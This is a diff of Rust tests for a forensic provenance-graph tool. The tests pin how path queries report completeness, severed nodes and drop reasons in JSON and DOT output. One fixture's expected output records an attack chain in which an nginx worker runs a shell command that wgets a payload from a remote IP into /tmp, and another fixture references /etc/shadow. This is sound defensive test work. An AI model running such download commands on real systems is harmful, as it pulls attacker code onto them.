@@ -190,7 +190,8 @@ fn path_json(fixture: &str, from: &str, to: &str, after: &str) -> serde_json::Va
 }
 
 fn path_doc(fixture: &str, from: &str, to: &str, after: &str) -> serde_json::Value {
-    let (out, _) = run_path_query(&snapshot(fixture), from, to, after, Format::Json).unwrap();
+    let (out, _) =
+        run_path_query(&snapshot(fixture), from, to, after, Format::Json, false).unwrap();
     serde_json::from_str(&out).expect("valid json")
 }
 
@@ -263,11 +264,17 @@ fn a_route_that_does_not_exist_is_still_a_json_document() {
         "pid:4721",
         "0",
         Format::Json,
+        false,
     )
     .unwrap();
     let doc: serde_json::Value = serde_json::from_str(&out).expect("valid json");
     assert_eq!(doc["schema_version"], 1);
-    assert_eq!(doc["results"].as_array().unwrap().len(), 0);
+    assert_eq!(
+        doc["results"].as_array().unwrap().len(),
+        1,
+        "a negative is ONE element carrying `route: null`, not an empty array"
+    );
+    assert!(doc["results"][0]["result"]["route"].is_null());
     assert_eq!(code.code(), 0);
 }
 
@@ -280,6 +287,7 @@ fn a_route_that_does_not_exist_is_still_a_digraph() {
         "pid:4721",
         "0",
         Format::Dot,
+        false,
     )
     .unwrap();
     assert!(out.starts_with("digraph aetia {"), "{out}");
@@ -314,6 +322,7 @@ fn a_missing_route_still_echoes_the_anchor_in_dot() {
         "pid:4991",
         "0",
         Format::Dot,
+        false,
     )
     .unwrap();
     assert!(out.contains("1970-01-01T00:00:00.000000000Z"), "{out}");
@@ -346,4 +355,556 @@ fn json_says_which_identity_survives_a_rebuild() {
     let doc = why_doc("wget-drop", "/tmp/vUgefal", no_budgets());
     let note = doc["identity"].as_str().expect("an identity note");
     assert!(note.contains("nodes[].entity"), "{note}");
+}
+
+// ---- path completeness ---------------------------------------------------
+
+/// Write a prebuilt graph beside the shared fixtures. The `path_severed_*`
+/// fixtures are not in `aetia_fixtures::all()`, so `snapshot(name)` cannot
+/// reach them. Each test passes its own name: tests run concurrently, and
+/// rewriting a snapshot truncates a file another test may be mmapping.
+fn write_fixture(name: &str, graph: aetia_graph::Graph) -> std::path::PathBuf {
+    let dir = std::env::temp_dir().join(format!("aetia-cli-machine-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let path = dir.join(format!("{name}.aetia"));
+    graph.write_snapshot(&path).unwrap();
+    path
+}
+
+fn path_out(name: &str, g: aetia_graph::Graph, from: &str, to: &str, format: Format) -> String {
+    let p = write_fixture(name, g);
+    let (out, code) = run_path_query(&p, from, to, "0", format, false).expect("query");
+    assert_eq!(code.code(), 0);
+    out
+}
+
+/// Join lines with a trailing newline, so each line of an expected output is
+/// written out and its order and inner spacing are pinned.
+fn lines(ls: &[&str]) -> String {
+    let mut s = ls.join("\n");
+    s.push('\n');
+    s
+}
+
+#[test]
+fn the_whole_incomplete_negative_dot_is_pinned_byte_for_byte() {
+    let out = path_out(
+        "dot-negative-incomplete",
+        aetia_fixtures::path_severed_frontier(),
+        "pid:100",
+        "path:/tmp/island",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"no path from pid:100 to path:/tmp/island at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so this absence is unproven\";",
+            "  labelloc=t;",
+            "}",
+        ])
+    );
+}
+
+#[test]
+fn the_whole_complete_negative_dot_is_pinned_byte_for_byte() {
+    let out = path_out(
+        "dot-negative-complete",
+        aetia_fixtures::false_dependency(),
+        "path:/etc/shadow",
+        "path:/tmp/vUgefal",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"no path from path:/etc/shadow to path:/tmp/vUgefal at or after 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: true   no expanded node had outbound edges dropped at ingest, so this absence is proven\";",
+            "  labelloc=t;",
+            "}",
+        ]),
+        "the picture affirms a proven absence too, and never by saying nothing"
+    );
+}
+
+/// A route is found AND the answer is incomplete. The severed node is on the
+/// route, so it is marked the way the closure renderer marks a severed frontier.
+#[test]
+fn the_whole_incomplete_route_dot_is_pinned_byte_for_byte() {
+    let out = path_out(
+        "dot-route-incomplete",
+        aetia_fixtures::path_severed_shallow(),
+        "pid:100",
+        "pid:101",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  labelloc=t;",
+            "  n0 [label=\"Process 100 start\", style=dashed, xlabel=\"severed frontier: an outbound edge of the start process was dropped\"];",
+            "  n1 [label=\"File /tmp/mid\"];",
+            "  n2 [label=\"Process 101 end\"];",
+            "  n0 -> n1 [label=\"Write\"];",
+            "  n1 -> n2 [label=\"Read\"];",
+            "}",
+        ])
+    );
+}
+
+#[test]
+fn the_whole_complete_route_dot_is_pinned_byte_for_byte() {
+    let out = path_out(
+        "dot-route-complete",
+        aetia_fixtures::wget_drop(),
+        "pid:4721",
+        "path:/tmp/vUgefal",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: true   no expanded node had outbound edges dropped at ingest, so no shorter route is hidden\";",
+            "  labelloc=t;",
+            "  n1 [label=\"Process 4721 nginx: worker process\"];",
+            "  n2 [label=\"Process 4988 /bin/sh -c wget http://81.49.200.166/vUgefal\"];",
+            "  n3 [label=\"Process 4991 wget http://81.49.200.166/vUgefal\"];",
+            "  n4 [label=\"File /tmp/vUgefal\"];",
+            "  n1 -> n2 [label=\"Spawn\"];",
+            "  n2 -> n3 [label=\"Spawn\"];",
+            "  n3 -> n4 [label=\"Write\"];",
+            "}",
+        ])
+    );
+}
+
+fn path_document(name: &str, g: aetia_graph::Graph, from: &str, to: &str) -> serde_json::Value {
+    let out = path_out(name, g, from, to, Format::Json);
+    serde_json::from_str(&out).expect("json")
+}
+
+const ANCHOR: &str = "1970-01-01T00:00:00.000000000Z";
+
+#[test]
+fn a_path_negative_emits_one_result_element_carrying_completeness() {
+    let doc = path_document(
+        "json-negative-incomplete",
+        aetia_fixtures::path_severed_frontier(),
+        "pid:100",
+        "path:/tmp/island",
+    );
+    assert_eq!(
+        doc,
+        serde_json::json!({
+            "schema_version": 1,
+            "identity": "node ids are local to this document and renumber on every build; nodes[].entity is the identity that survives one",
+            "results": [{
+                "query": {
+                    "kind": "path", "from": "pid:100", "to": "path:/tmp/island",
+                    "after": ANCHOR, "from_matches": 1, "to_matches": 1,
+                },
+                "result": {
+                    "route": null, "complete": false,
+                    "hops": null, "start_ts": null, "end_ts": null,
+                },
+                "nodes": [],
+                "edges": [],
+                "severed_at": [1],
+                "severed": [{
+                    "node": 1,
+                    "direction": "outbound",
+                    "reason": "the onward edges of /tmp/mid were dropped",
+                }],
+            }],
+        }),
+        "one element, route null, nodes/edges present and empty, severed_at a sibling of them"
+    );
+}
+
+#[test]
+fn a_complete_path_negative_says_so_in_json() {
+    let doc = path_document(
+        "json-negative-complete",
+        aetia_fixtures::false_dependency(),
+        "path:/etc/shadow",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(
+        doc["results"],
+        serde_json::json!([{
+            "query": {
+                "kind": "path", "from": "path:/etc/shadow", "to": "path:/tmp/vUgefal",
+                "after": ANCHOR, "from_matches": 1, "to_matches": 1,
+            },
+            "result": {
+                "route": null, "complete": true,
+                "hops": null, "start_ts": null, "end_ts": null,
+            },
+            "nodes": [],
+            "edges": [],
+            "severed_at": [],
+            "severed": [],
+        }])
+    );
+}
+
+/// A route is found and the answer is still incomplete.
+#[test]
+fn an_incomplete_route_reports_the_route_and_the_severed_nodes_in_json() {
+    let doc = path_document(
+        "json-route-incomplete",
+        aetia_fixtures::path_severed_shallow(),
+        "pid:100",
+        "pid:101",
+    );
+    let results = doc["results"].as_array().expect("results");
+    assert_eq!(results.len(), 1);
+    let r = &results[0];
+    assert_eq!(
+        r["result"],
+        serde_json::json!({
+            "route": {"from": 0, "to": 2},
+            "complete": false,
+            "hops": 2,
+            "start_ts": "1970-01-01T00:00:00.000001000Z",
+            "end_ts": "1970-01-01T00:00:00.000002000Z",
+        })
+    );
+    let ids: Vec<u64> = r["nodes"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|n| n["id"].as_u64().unwrap())
+        .collect();
+    assert_eq!(ids, vec![0, 1, 2]);
+    assert_eq!(r["edges"].as_array().unwrap().len(), 2);
+    assert_eq!(
+        r["severed_at"],
+        serde_json::json!([0]),
+        "bare ids, as the closure queries emit them"
+    );
+    assert_eq!(
+        r["severed"],
+        serde_json::json!([{
+            "node": 0,
+            "direction": "outbound",
+            "reason": "an outbound edge of the start process was dropped",
+        }]),
+        "the objects live in the sibling `severed` array"
+    );
+    assert!(
+        r["result"].get("severed_at").is_none() && r["result"].get("severed").is_none(),
+        "the severed lists are siblings of nodes, not fields of result"
+    );
+}
+
+#[test]
+fn a_complete_route_reports_complete_and_an_empty_severed_at_in_json() {
+    let doc = path_document(
+        "json-route-complete",
+        aetia_fixtures::wget_drop(),
+        "pid:4721",
+        "path:/tmp/vUgefal",
+    );
+    assert_eq!(doc["results"].as_array().unwrap().len(), 1);
+    let r = &doc["results"][0];
+    assert_eq!(r["result"]["complete"], true);
+    assert_eq!(r["result"]["hops"], 3);
+    assert_eq!(
+        r["result"]["route"],
+        serde_json::json!({"from": 1, "to": 4})
+    );
+    assert_eq!(r["nodes"].as_array().unwrap().len(), 4);
+    assert_eq!(r["edges"].as_array().unwrap().len(), 3);
+    assert_eq!(r["severed_at"], serde_json::json!([]));
+    assert_eq!(r["severed"], serde_json::json!([]));
+}
+
+/// Two pairs share severed nodes, discovered in an order that is neither
+/// sorted nor duplicate-free. `path:/tmp/s` is two files and neither reaches
+/// the target. Pair one expands `high` only; pair two expands `low` then
+/// `high`. The raw concatenation is therefore [high, low, high], and the
+/// document must hold [low, high]: nothing lost, sorted ascending, `high` once.
+#[test]
+fn severed_at_is_the_sorted_deduplicated_union_across_pairs() {
+    use aetia_graph::GraphBuilder;
+    use aetia_model::{
+        Attribution, EdgeKind, EntityId, EntityRef, Event, NodeAttrs, NodeKind, Severed, Timestamp,
+    };
+    fn proc_ref(id: u128, pid: u32) -> EntityRef {
+        let mut r = EntityRef::new(EntityId(id), NodeKind::Process);
+        r.attrs = NodeAttrs {
+            pid: Some(pid),
+            cmdline: Some(format!("proc{id}")),
+            ..NodeAttrs::default()
+        };
+        r
+    }
+    fn file_ref(id: u128, path: &str) -> EntityRef {
+        let mut r = EntityRef::new(EntityId(id), NodeKind::File);
+        r.attrs = NodeAttrs {
+            path: Some(path.to_string()),
+            ..NodeAttrs::default()
+        };
+        r
+    }
+    let mut b = GraphBuilder::new("test", "two-pairs-shared-severance");
+    let edges = [
+        // `low` (entity 1) is declared first so it takes the lower node id.
+        (file_ref(10, "/tmp/low-src"), proc_ref(1, 1)),
+        (file_ref(11, "/tmp/high-src"), proc_ref(2, 2)),
+        // pair one: the first /tmp/s reaches `high`.
+        (file_ref(20, "/tmp/s"), proc_ref(2, 2)),
+        // pair two: the second /tmp/s reaches `low`, then `high`.
+        (file_ref(21, "/tmp/s"), proc_ref(1, 1)),
+        (file_ref(21, "/tmp/s"), proc_ref(2, 2)),
+        // the target, reachable from nothing above.
+        (file_ref(30, "/tmp/elsewhere"), proc_ref(99, 99)),
+    ];
+    for (i, (src, dst)) in edges.into_iter().enumerate() {
+        b.push(Event {
+            ts: Timestamp(1_000 * (i as i64 + 1)),
+            kind: EdgeKind::Read,
+            src,
+            dst,
+            source_offset: i as u64 + 1,
+        });
+    }
+    b.note_drop(
+        &[
+            Attribution {
+                entity: EntityId(1),
+                severed: Severed::Outbound,
+            },
+            Attribution {
+                entity: EntityId(2),
+                severed: Severed::Outbound,
+            },
+        ],
+        "outbound edges dropped",
+    );
+    let p = write_fixture("json-union", b.freeze());
+    let (out, _) =
+        run_path_query(&p, "path:/tmp/s", "pid:99", "0", Format::Json, false).expect("query");
+    let v: serde_json::Value = serde_json::from_str(&out).expect("json");
+    let r = &v["results"][0];
+    assert_eq!(r["query"]["from_matches"], 2, "two pairs were searched");
+    assert_eq!(r["result"]["complete"], false);
+    assert!(r["result"]["route"].is_null());
+
+    // `low` and `high` are nodes 1 and 3 (each is declared after its source).
+    assert_eq!(
+        r["severed_at"],
+        serde_json::json!([1, 3]),
+        "both severed nodes, each exactly once, ascending"
+    );
+    let described: Vec<&serde_json::Value> = r["severed"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|s| &s["node"])
+        .collect();
+    assert_eq!(
+        described,
+        vec![&serde_json::json!(1), &serde_json::json!(3)],
+        "the object list agrees with the id list"
+    );
+}
+
+/// A severed node the search expanded but the route never visits is named in
+/// the graph label and is not drawn: dot renders the route, and inventing a
+/// node for it would misrepresent the picture.
+#[test]
+fn a_severed_node_off_the_route_is_in_the_label_and_not_drawn() {
+    let out = path_out(
+        "dot-off-route",
+        aetia_fixtures::path_severed_off_route(),
+        "pid:100",
+        "pid:101",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   1 expanded node had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  labelloc=t;",
+            "  n0 [label=\"Process 100 start\"];",
+            "  n1 [label=\"File /tmp/step\"];",
+            "  n3 [label=\"Process 101 end\"];",
+            "  n0 -> n1 [label=\"Write\"];",
+            "  n1 -> n3 [label=\"Read\"];",
+            "}",
+        ]),
+        "the severed /tmp/side is counted in the label and has no node line"
+    );
+    assert!(!out.contains("/tmp/side"), "{out}");
+}
+
+/// Each `severed` object carries ITS OWN node's drop reason, not the first
+/// severed node's reason repeated down the list.
+///
+/// Nothing else in the suite could tell those apart: four `path_severed_*`
+/// fixtures sever exactly one node, and `path_severed_ordered` and the
+/// `json-union` fixture above each sever two through a SINGLE `note_drop`, so
+/// both nodes read the same string and any node's reason satisfies every
+/// assertion. Appendix A tells an operator to read that reason to tell an
+/// expected gap from real damage, so a renderer that attached the wrong node's
+/// reason would point the investigation at the wrong telemetry record while the
+/// document still looked well-formed.
+#[test]
+fn each_severed_node_reports_its_own_drop_reason_in_json() {
+    let doc = path_document(
+        "json-two-reasons",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+    );
+    let r = &doc["results"][0];
+    assert_eq!(r["result"]["complete"], false);
+    assert_eq!(r["severed_at"], serde_json::json!([0, 1]));
+    assert_eq!(
+        r["severed"][0]["reason"],
+        serde_json::json!("an exec by the start process was never recorded"),
+        "node 0 is `start`"
+    );
+    assert_eq!(
+        r["severed"][1]["reason"],
+        serde_json::json!("a write by the mid process named a file no record defines"),
+        "node 1 is `mid`, and its reason is its own"
+    );
+    assert_ne!(
+        r["severed"][0]["reason"], r["severed"][1]["reason"],
+        "the fixture exists to make these differ"
+    );
+}
+
+/// `direction` says what the node LOST, derived from its severance flags, not
+/// which way the search was walking.
+///
+/// `path` only ever walks forward, so emitting the constant `"outbound"` looked
+/// harmless — but the closure queries derive the key, so a node severed both
+/// ways read `both` from `why` and `outbound` from `path` for the same
+/// severance, and a consumer reading `.severed[].direction` cannot be made to
+/// branch on which query produced the document. `mid` is severed in both
+/// directions in this fixture and `start` outbound only, so a constant cannot
+/// satisfy both rows.
+#[test]
+fn severed_direction_is_derived_from_the_node_not_from_the_search() {
+    let doc = path_document(
+        "json-derived-direction",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+    );
+    let r = &doc["results"][0];
+    assert_eq!(
+        r["severed"],
+        serde_json::json!([
+            {
+                "node": 0,
+                "direction": "outbound",
+                "reason": "an exec by the start process was never recorded",
+            },
+            {
+                "node": 1,
+                "direction": "both",
+                "reason": "a write by the mid process named a file no record defines",
+            },
+        ]),
+        "`mid` lost edges in both directions and must say so"
+    );
+}
+
+/// And the two queries agree about the same node, which is the property the
+/// derivation exists for: `path` and `why` both report `mid` with
+/// `direction: both`, and `path` must not under-report it as `outbound`.
+///
+/// `why` is anchored at the epoch so that `mid` has no time-valid incoming
+/// edge and is therefore a terminal: the closure rule is frontier-only, so a
+/// node it merely passed through is not a severed frontier. `path`'s rule is
+/// per expanded node, which is the documented difference between the two and
+/// not what this test is about — once both lists contain `mid`, its
+/// `direction` must agree.
+#[test]
+fn path_and_why_report_the_same_direction_for_the_same_node() {
+    let g = aetia_fixtures::path_severed_two_reasons();
+    let mid = g.nodes_by_pid(102)[0];
+    let p = write_fixture("json-direction-parity", g);
+
+    let (path_out, _) =
+        run_path_query(&p, "pid:100", "pid:101", "0", Format::Json, false).expect("path");
+    let path_doc: serde_json::Value = serde_json::from_str(&path_out).expect("json");
+    let from_path = path_doc["results"][0]["severed"]
+        .as_array()
+        .expect("severed")
+        .iter()
+        .find(|s| s["node"] == serde_json::json!(mid.0))
+        .map(|s| s["direction"].clone());
+
+    let (why_out, _) = run_closure_query(
+        &p,
+        QueryKind::Why,
+        "pid:102",
+        None,
+        Some("0"),
+        no_budgets(),
+        Format::Json,
+        false,
+        false,
+    )
+    .expect("why");
+    let why_doc: serde_json::Value = serde_json::from_str(&why_out).expect("json");
+    let from_why = why_doc["results"][0]["severed"]
+        .as_array()
+        .expect("severed")
+        .iter()
+        .find(|s| s["node"] == serde_json::json!(mid.0))
+        .map(|s| s["direction"].clone());
+
+    assert_eq!(from_path, Some(serde_json::json!("both")), "{path_out}");
+    assert_eq!(from_why, from_path, "one node, one answer: {why_out}");
+}
+
+/// The same per-node reason, in the third renderer: dot annotates each severed
+/// node ON THE ROUTE with its own reason, and both of these are on the route.
+#[test]
+fn each_severed_route_node_reports_its_own_drop_reason_in_dot() {
+    let out = path_out(
+        "dot-two-reasons",
+        aetia_fixtures::path_severed_two_reasons(),
+        "pid:100",
+        "pid:101",
+        Format::Dot,
+    );
+    assert_eq!(
+        out,
+        lines(&[
+            "digraph aetia {",
+            "  rankdir=LR;",
+            "  node [shape=box];",
+            "  label=\"path   after: 1970-01-01T00:00:00.000000000Z   from: 1 match   to: 1 match   complete: false   2 expanded nodes had outbound edges dropped at ingest, so a shorter route may exist that this graph cannot show\";",
+            "  labelloc=t;",
+            "  n0 [label=\"Process 100 start\", style=dashed, xlabel=\"severed frontier: an exec by the start process was never recorded\"];",
+            "  n1 [label=\"Process 102 mid\", style=dashed, xlabel=\"severed frontier: a write by the mid process named a file no record defines\"];",
+            "  n2 [label=\"Process 101 end\"];",
+            "  n0 -> n1 [label=\"Spawn\"];",
+            "  n1 -> n2 [label=\"Spawn\"];",
+            "}",
+        ]),
+        "two reasons, each on the node it belongs to"
+    );
 }
